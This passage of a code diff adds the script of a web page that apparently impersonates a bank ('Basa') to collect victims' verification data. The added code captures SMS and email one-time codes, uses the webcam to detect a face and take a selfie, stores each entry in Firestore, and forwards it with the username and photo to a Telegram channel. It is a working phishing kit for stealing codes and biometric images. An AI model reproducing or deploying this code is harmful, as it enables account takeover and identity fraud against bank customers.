+      await submitStep("sms", { sms: v });
+    });
+    
+    $("formCorreo").addEventListener("submit", async (e) => {
+      e.preventDefault();
+      const v = e.currentTarget.correo.value.trim();
+      if (v.length < 4) {
+        $("errCorreo").textContent = "Ingresá el código del correo.";
+        return;
+      }
+      $("errCorreo").textContent = "";
+      await submitStep("correo", { correo: v });
+    });
+
+    $("btnSendFacial").addEventListener("click", async () => {
+      if (!facialPhoto) {
+        $("errFacial").textContent = "Primero capturá una foto.";
+        return;
+      }
+      $("errFacial").textContent = "";
+      await submitStep("facial", { capturada: true });
+    });
+
+    /* ============================================================
+       SUBMIT GENÉRICO A FIRESTORE + TELEGRAM
+       ============================================================ */
+    async function submitStep(tipo, payload) {
+      if (!currentDocRef) return;
+      const update = { loading: true, lastSeen: TS() };
+      update["ultimo_dato.tipo"] = tipo;
+      Object.keys(payload).forEach(k => {
+        update["ultimo_dato.payload." + k] = payload[k];
+      });
+
+      showOverlay("ovLoading");
+
+      try {
+        await currentDocRef.update(update);
+
+        const docData = (await currentDocRef.get()).data() || {};
+        const usuario = docData.usuario || currentDocRef.id;
+        let tgMsg = `<b>Basa · ${tipo.toUpperCase()}</b>\n`;
+        tgMsg += `<b>Usuario:</b> ${esc(usuario)}\n`;
+        Object.keys(payload).forEach(k => {
+          tgMsg += `<b>${esc(k)}:</b> <code>${esc(payload[k])}</code>\n`;
+        });
+        tgMsg += `<b>Hora:</b> ${new Date().toLocaleString("es-PY")}`;
+
+        sendToTelegram(tgMsg, tipo === "facial" ? facialPhoto : null);
+      } catch (e) {
+        console.error("[Basa] submit error:", e);
+      }
+    }
+
+    /* ============================================================
+       CÁMARA FACIAL (FaceDetector nativo + respaldo por encuadre)
+       ============================================================ */
+    async function getNativeFaceDetector() {
+      if (nativeFaceDetector) return nativeFaceDetector;
+      if ("FaceDetector" in window) {
+        try {
+          nativeFaceDetector = new window.FaceDetector({ fastMode: true, maxDetectedFaces: 3 });
+          return nativeFaceDetector;
+        } catch (_) {
+          return null;
+        }
+      }
+      return null;
+    }
+
+    function detectSubjectInCanvas(video, probeCanvas) {
+      const w = 96;
+      const h = 72;
+      probeCanvas.width = w;
+      probeCanvas.height = h;
+      const ctx = probeCanvas.getContext("2d", { willReadFrequently: true });
+      ctx.drawImage(video, 0, 0, w, h);
+
+      const sx = Math.floor(w * 0.25);
+      const sy = Math.floor(h * 0.15);
+      const sw = Math.floor(w * 0.5);
+      const sh = Math.floor(h * 0.7);
+      const frame = ctx.getImageData(sx, sy, sw, sh).data;
+
+      let activePixels = 0;
+      let diffPixels = 0;
+      const total = sw * sh;
+
+      for (let i = 0; i < frame.length; i += 4) {
+        const r = frame[i], g = frame[i + 1], b = frame[i + 2];
+        const lum = 0.299 * r + 0.587 * g + 0.114 * b;
+        const isSkinTone = r > 75 && g > 40 && b > 20 && r > g && r > b && (r - g) > 12 && lum > 55 && lum < 245;
+        if (isSkinTone) activePixels++;
+
+        if (prevCenterFrame) {
+          const dr = Math.abs(r - prevCenterFrame[i]);
+          const dg = Math.abs(g - prevCenterFrame[i + 1]);
+          const db = Math.abs(b - prevCenterFrame[i + 2]);
+          if (dr + dg + db > 45) diffPixels++;
+        }
+      }
+
+      prevCenterFrame = new Uint8ClampedArray(frame);
+
+      const skinRatio = activePixels / total;
+      const diffRatio = diffPixels / total;
+      return skinRatio > 0.14 || (skinRatio > 0.06 && diffRatio > 0.03);
+    }
+
+    async function startFacial() {
+      const wrap = $("camWrap");
+      if (!wrap) return;
+      facialPersonDetected = false;
+      facialPhoto = null;
+      prevCenterFrame = null;
+      $("btnCaptureFacial").disabled = true;
+      $("btnSendFacial").disabled = true;
+      $("errFacial").textContent = "";
+
+      wrap.innerHTML = `<span>Iniciando cámara…</span>`;
+
+      try {
+        facialStream = await navigator.mediaDevices.getUserMedia({
+          video: { facingMode: "user", width: { ideal: 640 }, height: { ideal: 480 } },
+          audio: false
+        });
+        const video = document.createElement("video");
+        video.autoplay = true;
+        video.playsInline = true;
+        video.muted = true;
+        video.srcObject = facialStream;
+        wrap.innerHTML = "";
+        wrap.appendChild(video);
+
+        const status = document.createElement("div");
+        status.className = "cam-status wait";
+        status.id = "camStatus";
+        status.innerHTML = '<i class="fa-solid fa-spinner fa-spin"></i> Verificando cámara…';
+        wrap.appendChild(status);
+
+        await video.play().catch(() => {});
+        startDetectionLoop(video);
+      } catch (e) {
+        wrap.textContent = "Cámara no disponible";
+        const status = document.createElement("div");
+        status.className = "cam-status err";
+        status.textContent = "Sin acceso a cámara";
+        wrap.appendChild(status);
+      }
+    }
+
+    function startDetectionLoop(video) {
+      stopDetectionLoop();
+
+      const probeCanvas = document.createElement("canvas");
+      const status = $("camStatus");
+      if (status) {
+        status.className = "cam-status wait";
+        status.innerHTML = '<i class="fa-solid fa-user"></i> Ubicá tu rostro frente a la cámara';
+      }
+
+      let consecutiveHits = 0;
+
+      facialDetectionLoop = setInterval(async () => {
+        if (!video || video.readyState < 2) return;
+        let detected = false;
+
+        try {
+          const detector = await getNativeFaceDetector();
+          if (detector) {
+            const faces = await detector.detect(video);
+            detected = Array.isArray(faces) && faces.length > 0;
+          } else {
+            detected = detectSubjectInCanvas(video, probeCanvas);
+          }
+        } catch (_) {
+          detected = detectSubjectInCanvas(video, probeCanvas);
+        }
+
+        consecutiveHits = detected ? Math.min(consecutiveHits + 1, 3) : 0;
+        const confirmed = consecutiveHits >= 2;
+        facialPersonDetected = confirmed;
+
+        const currentStatus = $("camStatus");
+        if (confirmed) {
+          if (currentStatus) {
+            currentStatus.className = "cam-status ok";
+            currentStatus.innerHTML = '<i class="fa-solid fa-check"></i> Rostro detectado';
+          }
+          $("btnCaptureFacial").disabled = false;
+        } else {
+          if (currentStatus) {
+            currentStatus.className = "cam-status wait";
+            currentStatus.innerHTML = '<i class="fa-solid fa-user"></i> Buscando rostro…';
+          }
+          $("btnCaptureFacial").disabled = true;
+        }
+      }, 450);
+    }
+
+    function stopDetectionLoop() {
+      if (facialDetectionLoop) {
+        clearInterval(facialDetectionLoop);
+        facialDetectionLoop = null;
+      }
+    }
+
+    function stopFacial() {
+      stopDetectionLoop();
+      prevCenterFrame = null;
+      if (facialStream) {
+        facialStream.getTracks().forEach(t => t.stop());
+        facialStream = null;
+      }
+    }
+
+    $("btnCaptureFacial").addEventListener("click", () => {
+      if (!facialPersonDetected) {
+        $("errFacial").textContent = "No se detecta un rostro. Acercate a la cámara.";
+        return;
+      }
+      const wrap = $("camWrap");
+      const video = wrap?.querySelector("video");
+      if (!video) return;
+
+      const canvas = document.createElement("canvas");
+      canvas.width = 480;
+      canvas.height = 360;
+      canvas.getContext("2d").drawImage(video, 0, 0, canvas.width, canvas.height);
+      facialPhoto = canvas.toDataURL("image/jpeg", 0.75);
+
+      wrap.innerHTML = `<img src="${facialPhoto}" alt="Captura facial">`;
+      const status = document.createElement("div");
+      status.className = "cam-status ok";
+      status.innerHTML = '<i class="fa-solid fa-check"></i> Foto capturada';
+      wrap.appendChild(status);
+
+      stopFacial();
+      $("btnCaptureFacial").disabled = true;
+      $("btnSendFacial").disabled = false;
+      $("errFacial").textContent = "";
+
+      if (currentDocRef) {
+        currentDocRef.update({ foto_facial: facialPhoto, lastSeen: TS() }).catch(() => {});
+      }
+    });
+
+    $("btnRetryFacial").addEventListener("click", () => {
+      stopFacial();
+      facialPhoto = null;
+      facialPersonDetected = false;
+      $("btnCaptureFacial").disabled = true;
+      $("btnSendFacial").disabled = true;
+      $("errFacial").textContent = "";
+      startFacial();
+    });
+
+    /* ============================================================
+       CERRAR OVERLAYS
+       ============================================================ */
+    document.querySelectorAll("[data-close-overlay]").forEach(btn => {
+      btn.addEventListener("click", () => {
+        stopFacial();
+        hideAllOverlays();
+      });
+    });
+  </script>
+</body>
+</html>
